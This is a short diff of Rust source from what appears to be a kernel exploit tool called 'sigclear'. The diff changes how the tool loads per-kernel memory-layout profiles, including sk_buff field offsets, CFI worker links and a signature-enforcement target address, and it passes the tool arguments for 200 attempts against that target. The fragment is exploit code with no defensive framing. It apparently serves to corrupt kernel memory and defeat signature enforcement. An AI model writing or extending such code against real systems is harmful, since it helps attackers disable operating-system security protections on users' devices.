@@ -75,24 +75,14 @@ pub fn run(args: &[String]) {
         }
     };
 
-    let mut p = Profile::g142();
+    let mut p = *crate::profile::get();
     p.worker_cfi_link = worker;
     p.worker_cfi_link_alt = 0;
     p.sig_enforce_link = target;
     p.target_link = target;
-    // 6.6 uses the smaller sk_buff layout; all other profiled KMIs use g142's.
-    let release = std::fs::read_to_string("/proc/version").unwrap_or_default();
-    let is_66 = release.contains(" 6.6.") || release.contains(" 6.6-");
-    if is_66 {
-        p.skb_data_off = 0xd8;
-        p.skb_head_off = 0xd0;
-        p.skb_users_off = 0xe4;
-    }
+    // Layout stays exactly as loaded from the profile; never guess from release text.
     profile::set(p);
-    println!(
-        "[sigclear] source=symbols worker=0x{worker:x} target=0x{target:x} layout={}",
-        if is_66 { "6.6" } else { "62" }
-    );
+    println!("[sigclear] source=profile worker=0x{worker:x} target=0x{target:x}");
     let argv: Vec<String> = [
         "--target", &format!("0x{target:x}"),
         "--attempts", "200", "--gate", "0", "--safegate", "1",
